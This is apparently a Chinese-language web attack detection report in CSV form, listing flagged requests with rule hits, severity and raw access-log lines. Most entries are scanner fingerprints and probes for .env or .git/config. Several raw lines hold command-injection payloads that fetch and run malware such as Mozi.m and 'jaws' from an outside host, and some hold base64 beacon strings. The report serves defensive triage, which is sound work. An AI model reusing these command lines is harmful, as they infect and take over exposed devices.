@@ -1,0 +1,80 @@
+﻿时间,源IP,攻击类型,等级,评分,命中规则,判定依据,原始日志,AI研判
+
+2026-12-15 15:01:07,203.0.113.138,命令注入,严重,10,cmdi_subshell,子命令替换，用来拼接执行结果（cmdi_subshell）。归一化后的载荷：lv|'|'|VHJvamFuX0M0NkY2RTk=|'|'|MARK|'|'|user|'|'|2013-11-22|'|'||'|'|Wi…（同类共 2 次，涉及 2 个路径：lv|'|'|VHJvamFuX0M0NkY2RTk=|'|'|MARK|'|'|user|'|'|2013-11-22|'|'||'|'|Win XP|'|'|No|'|'|0.6.4|'|'|..|'|'||'|'|[endof]、145.ll|'|'|SGFjS2VkX0Q0OTkwNjI3|'|'|WIN-JNAPIER0859|'|'|JNapier|'|'|19-02-01|'|'||'|'|Win 7 Professional SP1 x64|'|'|No|'|'|0.7d|'|'|..|'|'|AA==|'|'|112.inf|'|'|SGFjS2VkDQoxOTIuMTY4LjkyLjIyMjo1NTUyDQpEZXNrdG9wDQpjbGllbnRhLmV4ZQ0KRmFsc2UNCkZhbHNlDQpUcnVlDQpGYWxzZQ==12.act|'|'|AA==；12-15 15:01:06 ~ 12-15 15:01:07）,"203.0.113.138 - - [15/Dec/2026:15:01:07 +0800] ""145.ll|'|'|SGFjS2VkX0Q0OTkwNjI3|'|'|WIN-JNAPIER0859|'|'|JNapier|'|'|19-02-01|'|'||'|'|Win 7 Professional SP1 x64|'|'|No|'|'|0.7d|'|'|..|'|'|AA==|'|'|112.inf|'|'|SGFjS2VkDQoxOTIuMTY4LjkyLjIyMjo1NTUyDQpEZXNrdG9wDQpjbGllbnRhLmV4ZQ0KRmFsc2UNCkZhbHNlDQpUcnVlDQpGYWxzZQ==12.act|'|'|AA=="" 400 150 ""-"" ""-"" ""rt=0.175"" ""b=-"" ""port=80""",
+
+2026-12-15 23:09:41,198.51.100.116,命令注入,严重,10,cmdi_subshell,子命令替换，用来拼接执行结果（cmdi_subshell）。归一化后的载荷：238\x00ll|'|'|SGFjS2VkX0Q3NUU2QUFB|'|'|WIN-QZN7FJ7D1O|'|'|Administrator|'|'|19-11-28|'|'||'|'|Win 10 Pro x64|'|'|No|'|'|S17|'|'|..|'|'|SW5ib3ggLSBPdXRsb29rIERhd…,"198.51.100.116 - - [15/Dec/2026:23:09:41 +0800] ""238\x00ll|'|'|SGFjS2VkX0Q3NUU2QUFB|'|'|WIN-QZN7FJ7D1O|'|'|Administrator|'|'|19-11-28|'|'||'|'|Win 10 Pro x64|'|'|No|'|'|S17|'|'|..|'|'|SW5ib3ggLSBPdXRsb29rIERhdGEgRmlsZSAtIE1pY3Jvc29mdCBPdXRsb29rAA==|'|'|"" 400 150 ""-"" ""-"" ""rt=0.186"" ""b=-"" ""port=80""",
+
+2026-12-15 15:55:06,203.0.113.28,命令注入,严重,10,cmdi_sep,命令分隔符后接系统命令，典型 RCE 探测（cmdi_sep）。归一化后的载荷：27;wget http://%s:%d/Mozi.m -O -> /tmp/Mozi.m;chmod 777 /tmp/Mozi.m;/tmp/Mozi.m dlink.mips'$ HTTP/1.0,"203.0.113.28 - - [15/Dec/2026:15:55:06 +0800] ""27;wget%20http://%s:%d/Mozi.m%20-O%20->%20/tmp/Mozi.m;chmod%20777%20/tmp/Mozi.m;/tmp/Mozi.m%20dlink.mips%27$ HTTP/1.0"" 400 150 ""-"" ""-"" ""rt=0.282"" ""b=-"" ""port=80""",
+
+2026-12-15 10:48:23,198.51.100.170,命令注入,严重,10,cmdi_sep,命令分隔符后接系统命令，典型 RCE 探测（cmdi_sep）。归一化后的载荷：/shell?cd /tmp;rm -rf *;wget 203.0.113.145/jaws;sh /tmp/jaws,"198.51.100.170 - - [15/Dec/2026:10:48:23 +0800] ""GET /shell?cd+/tmp;rm+-rf+*;wget+203.0.113.145/jaws;sh+/tmp/jaws HTTP/1.1"" 404 531 ""-"" ""Hello, world"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 06:51:39,198.51.100.152,分布式扫描,高,7,behav_distributed_scan,"7 个不同 IP 在 3342 秒内请求同一路径 /boaform/adminformLogout//boaform/admin/login.asp，UA 完全一致（116/116 为错误状态码），判断为分布式扫描：各源只发一次，绕开基于单 IP 的限速与封禁。源 IP：198.51.100.155, 203.0.113.229, 198.51.100.251, 198.51.100.152, 203.0.113.159, 198.51.100.234, 192.0.2.27；UA：Mozilla/5.0","198.51.100.152 - - [15/Dec/2026:06:51:39 +0800] ""GET /boaform/adminformLogout//boaform/admin/login.asp HTTP/1.0"" 404 531 ""-"" ""Mozilla/5.0"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 13:12:25,203.0.113.40,敏感文件探测,中,10,sens_env,配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env（同类共 3 次，涉及 1 个路径：/.env；12-15 07:02:18 ~ 12-15 13:12:25）,"203.0.113.40 - - [15/Dec/2026:13:12:25 +0800] ""GET /.env HTTP/1.1"" 200 827 ""-"" ""curl/7.88.1"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 15:03:09,203.0.113.251,敏感文件探测,中,10,sens_env|sens_vcs,配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env（同类共 2 次，涉及 2 个路径：/.env、/.git/config；12-15 15:02:23 ~ 12-15 15:03:09）,"203.0.113.251 - - [15/Dec/2026:15:03:09 +0800] ""GET /.git/config HTTP/1.1"" 200 325 ""-"" ""Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.61 Safari/537.36"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 23:43:09,192.0.2.219,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：paloaltonetworks（自动化工具特征；同类请求已合并）,"192.0.2.219 - - [15/Dec/2026:23:43:09 +0800] ""GET / HTTP/1.1"" 200 2714 ""-"" ""Hello from Palo Alto Networks, find out more about our scans in https://docs-cortex.paloaltonetworks.com/r/1/Cortex-Xpanse/Scanning-activity"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 23:40:06,198.51.100.126,敏感文件探测,中,10,sens_env,配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env,"198.51.100.126 - - [15/Dec/2026:23:40:06 +0800] ""GET /.env HTTP/1.1"" 200 827 ""-"" ""Mozilla/5.0 zgrab/0.x"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 23:40:06,198.51.100.126,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）,"198.51.100.126 - - [15/Dec/2026:23:40:06 +0800] ""GET /.env HTTP/1.1"" 200 827 ""-"" ""Mozilla/5.0 zgrab/0.x"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 22:21:51,192.0.2.32,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：ForestEngine（测绘/资产发现引擎，行为接近爬虫但目标明确；同类请求已合并）,"192.0.2.32 - - [15/Dec/2026:22:21:51 +0800] ""GET / HTTP/1.1"" 200 2714 ""-"" ""Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36 ForestEngine/1.0 (+https://forestengine.net/#opt-out)"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 22:15:49,192.0.2.195,敏感文件探测,中,10,sens_env,配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env,"192.0.2.195 - - [15/Dec/2026:22:15:49 +0800] ""GET /.env HTTP/1.1"" 200 827 ""-"" ""Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/65.0.3325.181 Safari/537.36"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 21:36:57,192.0.2.222,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）,"192.0.2.222 - - [15/Dec/2026:21:36:57 +0800] ""GET /druid/index.html HTTP/1.1"" 404 455 ""-"" ""Mozilla/5.0 zgrab/0.x"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 20:32:58,192.0.2.185,协议误用探测,中,3,behav_http_400_burst,300 秒内 3 次；状态码 [400]；首字节 0x16（TLS Handshake），判断为对明文端口发起 HTTPS 请求；UA：-,"192.0.2.185 - - [15/Dec/2026:20:32:58 +0800] ""\x16\x03\x01\x05\xC0\x01\x00\x05\xBC\x03\x032\xAF\xBB_X\x8A\xB1\x13p\x09\x9A\x86\x90\xCB\xE4\x90\x88\x1D\xA0\xF7\xB1B\x0F]I\x96Xu.\x198K \x18\xD6D\x94\xC3\xF1\xBC[\x00\xC8\xB5#\xDB\xEE\xD0\xBA)g\xC8\xEB\xC3\x0E\xEA)\xB0q\xF0N\x00\xF3\xEB\x13\x00&\xCC\xA8\xCC\xA9\xC0/\xC00\xC0+\xC0,\xC0\x13\xC0\x09\xC0\x14\xC0"" 400 150 ""-"" ""-"" ""rt=5.004"" ""b=-"" ""port=80""",
+
+2026-12-15 20:32:46,192.0.2.185,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：CensysInspect（Censys 的测绘探针，全公网周期扫描；同类请求已合并）,"192.0.2.185 - - [15/Dec/2026:20:32:46 +0800] ""GET / HTTP/1.1"" 200 2714 ""-"" ""Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 19:48:31,192.0.2.112,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：FlowIQLabsBot（测绘类爬虫，批量探测公网 HTTP 服务指纹；同类请求已合并）,"192.0.2.112 - - [15/Dec/2026:19:48:31 +0800] ""GET / HTTP/1.1"" 200 5512 ""-"" ""Mozilla/5.0 (compatible; FlowIQLabsBot/1.0; +https://flowiq-labs.com/scanning-info)"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 17:59:35,192.0.2.192,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）,"192.0.2.192 - - [15/Dec/2026:17:59:35 +0800] ""GET / HTTP/1.1"" 200 2714 ""-"" ""Mozilla/5.0 zgrab/0.x"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 17:32:04,203.0.113.220,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）,"203.0.113.220 - - [15/Dec/2026:17:32:04 +0800] ""GET /actuator/health HTTP/1.1"" 404 455 ""-"" ""Mozilla/5.0 zgrab/0.x"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 15:58:15,203.0.113.12,敏感文件探测,中,10,sens_conf,应用主配置文件，通常含数据库口令（sens_conf）。归一化后的载荷：/admin/config.php,"203.0.113.12 - - [15/Dec/2026:15:58:15 +0800] ""GET /admin/config.php HTTP/1.0"" 404 531 ""-"" ""xfa1"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 15:17:38,192.0.2.18,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：paloaltonetworks（自动化工具特征；同类请求已合并）,"192.0.2.18 - - [15/Dec/2026:15:17:38 +0800] ""GET / HTTP/1.0"" 200 5512 ""-"" ""Hello from Palo Alto Networks, find out more about our scans in https://docs-cortex.paloaltonetworks.com/r/1/Cortex-Xpanse/Scanning-activity"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 15:01:08,203.0.113.138,协议误用探测,中,3,behav_http_400_burst,300 秒内 3 次；状态码 [400]；请求行含不可打印/转义字节，非正常 HTTP 客户端；UA：-,"203.0.113.138 - - [15/Dec/2026:15:01:08 +0800] ""H\x00\x00\x00tj\xA8\x9E#D\x98+\xCA\xF0\xA7\xBBl\xC5\x19\xD7\x8D\xB6\x18\xEDJ\x1En\xC1\xF9xu[l\xF0E\x1D-j\xEC\xD4xL\xC9r\xC9\x15\x10u\xE0%\x86Rtg\x05fv\x86]%\xCC\x80\x0C\xE8\xCF\xAE\x00\xB5\xC0f\xC8\x8DD\xC5\x09\xF4"" 400 150 ""-"" ""-"" ""rt=0.183"" ""b=-"" ""port=80""",
+
+2026-12-15 15:00:13,192.0.2.227,目录扫描,中,5,behav_404_burst,60 秒内产生 5 次 404，涉及 5 个不同路径（判定档位：路径分散），符合目录爆破特征,"192.0.2.227 - - [15/Dec/2026:15:00:13 +0800] ""GET /api/sonicos/tfa HTTP/1.1"" 404 455 ""-"" ""Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/92.0.4515.159 Safari/537.36"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 14:44:53,192.0.2.54,目录扫描,中,8,behav_404_burst,60 秒内产生 8 次 404，涉及 8 个不同路径（判定档位：请求量异常），符合目录爆破特征,"192.0.2.54 - - [15/Dec/2026:14:44:53 +0800] ""GET /login.jsp HTTP/1.1"" 404 455 ""-"" ""Mozilla/5.0 (compatible; GenomeCrawlerd/1.0; +https://www.nokia.com/genomecrawler)"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 13:46:54,203.0.113.104,敏感文件探测,中,10,sens_vcs,版本库目录可被还原出全部源码（sens_vcs）。归一化后的载荷：/.git/config,"203.0.113.104 - - [15/Dec/2026:13:46:54 +0800] ""GET /.git/config HTTP/1.1"" 200 325 ""-"" ""Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 12:36:50,192.0.2.58,目录扫描,中,5,behav_404_burst,60 秒内产生 5 次 404，涉及 5 个不同路径（判定档位：路径分散），符合目录爆破特征,"192.0.2.58 - - [15/Dec/2026:12:36:50 +0800] ""GET /weblogin.cgi HTTP/1.1"" 404 531 ""-"" ""Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Safari/537.36"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 12:28:47,203.0.113.135,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）,"203.0.113.135 - - [15/Dec/2026:12:28:47 +0800] ""GET / HTTP/1.1"" 200 2714 ""-"" ""Mozilla/5.0 zgrab/0.x"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 12:08:01,203.0.113.55,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）,"203.0.113.55 - - [15/Dec/2026:12:08:01 +0800] ""GET / HTTP/1.1"" 200 2714 ""-"" ""Mozilla/5.0 zgrab/0.x"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 10:32:59,198.51.100.188,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）,"198.51.100.188 - - [15/Dec/2026:10:32:59 +0800] ""GET /developmentserver/metadatauploader HTTP/1.1"" 404 455 ""-"" ""Mozilla/5.0 zgrab/0.x"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 10:29:09,192.0.2.20,敏感文件探测,中,10,sens_vcs,版本库目录可被还原出全部源码（sens_vcs）。归一化后的载荷：/.git/config,"192.0.2.20 - - [15/Dec/2026:10:29:09 +0800] ""GET /.git/config HTTP/1.1"" 200 325 ""-"" ""HTC_Dream Mozilla/5.0 (Linux; U; Android 1.5; en-ca; Build/CUPCAKE) AppleWebKit/528.5  (KHTML, like Gecko) Version/3.1.2 Mobile Safari/525.20.1"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 10:16:37,203.0.113.96,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：ForestEngine（测绘/资产发现引擎，行为接近爬虫但目标明确；同类请求已合并）,"203.0.113.96 - - [15/Dec/2026:10:16:37 +0800] ""GET / HTTP/1.1"" 200 2714 ""-"" ""Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36 ForestEngine/1.0 (+https://forestengine.net/#opt-out)"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 09:56:56,198.51.100.62,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）,"198.51.100.62 - - [15/Dec/2026:09:56:56 +0800] ""GET /aaa9 HTTP/1.1"" 404 455 ""-"" ""Mozilla/5.0 zgrab/0.x"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 09:26:03,192.0.2.92,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）,"192.0.2.92 - - [15/Dec/2026:09:26:03 +0800] ""GET / HTTP/1.1"" 200 2714 ""-"" ""Mozilla/5.0 zgrab/0.x"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 09:05:00,198.51.100.7,敏感文件探测,中,10,sens_env,配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env,"198.51.100.7 - - [15/Dec/2026:09:05:00 +0800] ""GET /.env HTTP/1.1"" 200 827 ""-"" ""Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/81.0.4044.129 Safari/537.36"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 08:46:49,203.0.113.91,敏感文件探测,中,10,sens_env,配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env,"203.0.113.91 - - [15/Dec/2026:08:46:49 +0800] ""GET /.env HTTP/1.1"" 200 827 ""-"" ""Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/81.0.4044.129 Safari/537.36"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 05:33:36,192.0.2.92,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）,"192.0.2.92 - - [15/Dec/2026:05:33:36 +0800] ""GET / HTTP/1.1"" 200 2714 ""-"" ""Mozilla/5.0 zgrab/0.x"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 05:27:41,203.0.113.184,目录扫描,中,5,behav_404_burst,60 秒内产生 5 次 404，涉及 5 个不同路径（判定档位：路径分散），符合目录爆破特征,"203.0.113.184 - - [15/Dec/2026:05:27:41 +0800] ""GET /internal_forms_authentication HTTP/1.1"" 404 455 ""-"" ""Mozilla/5.0 AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 05:26:55,192.0.2.205,目录扫描,中,5,behav_404_burst,60 秒内产生 5 次 404，涉及 5 个不同路径（判定档位：路径分散），符合目录爆破特征,"192.0.2.205 - - [15/Dec/2026:05:26:55 +0800] ""GET /jasperserver-pro/login.html HTTP/1.1"" 404 455 ""-"" ""Mozilla/5.0 AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 05:26:41,198.51.100.248,目录扫描,中,5,behav_404_burst,60 秒内产生 5 次 404，涉及 5 个不同路径（判定档位：路径分散），符合目录爆破特征,"198.51.100.248 - - [15/Dec/2026:05:26:41 +0800] ""GET /js/NewWindow_2_all.js HTTP/1.1"" 404 455 ""-"" ""Mozilla/5.0 AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36"" ""rt=0.000"" ""b=-"" ""port=80""",
+
+2026-12-15 02:34:23,192.0.2.13,扫描器指纹,中,10,ua_scanner,User-Agent 暴露自动化工具特征：paloaltonetworks（自动化工具特征；同类请求已合并）,"192.0.2.13 - - [15/Dec/2026:02:34:23 +0800] ""GET / HTTP/1.1"" 200 2714 ""-"" ""Hello from Palo Alto Networks, find out more about our scans in https://docs-cortex.paloaltonetworks.com/r/1/Cortex-Xpanse/Scanning-activity"" ""rt=0.000"" ""b=-"" ""port=80""",
+
